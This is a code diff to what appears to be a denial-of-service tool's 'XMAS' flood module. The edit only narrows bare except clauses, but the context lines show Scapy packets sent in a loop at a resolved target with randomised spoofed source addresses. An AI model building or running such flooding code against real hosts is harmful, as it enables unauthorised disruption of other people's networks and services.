@@ -41,7 +41,7 @@ def xmasize(ip, sport, rounds):
             IP_p.src = randIP()
             try:
                 IP_p.dst = ip
-            except:
+            except (OSError, socket.error, ssl.SSLError, Scapy_Exception):
                 print("[Error] [AI] [XMAS] Imposible to resolve IP from 'target' -> [Aborting!]\n")
                 break
             TCP_l = TCP()
@@ -54,9 +54,9 @@ def xmasize(ip, sport, rounds):
                 send(IP_p/TCP_l, verbose=0)
                 print("[Info] [AI] [XMAS] Firing 'ionized quartz' ["+str(n)+"] -> [IONIZING!]")
                 time.sleep(1) # sleep time required for balanced sucess
-            except:
+            except (OSError, socket.error, ssl.SSLError, Scapy_Exception):
                 print("[Error] [AI] [XMAS] Failed to engage with 'ionized quartz' ["+str(n)+"]")
-    except:
+    except Exception:  # was: bare except
         print("[Error] [AI] [XMAS] Failing to engage... -> Is still target online? -> [Checking!]")
 
 class XMAS(object):
@@ -70,7 +70,7 @@ class XMAS(object):
             sport = 443
         try:
             ip = socket.gethostbyname(target)
-        except:
+        except (OSError, socket.error, ssl.SSLError):
             try:
                 import dns.resolver
                 r = dns.resolver.Resolver()
@@ -79,7 +79,7 @@ class XMAS(object):
                 a = r.resolve(url.netloc, "A") # A record
                 for rd in a:
                     ip = str(rd)
-            except:
+            except Exception:  # was: bare except
                 ip = target
         if ip == "127.0.0.1" or ip == "localhost":
             print("[Info] [AI] [XMAS] Sending message '1/0 %====D 2 Ur ;-0' to 'localhost' -> [OK!]\n")
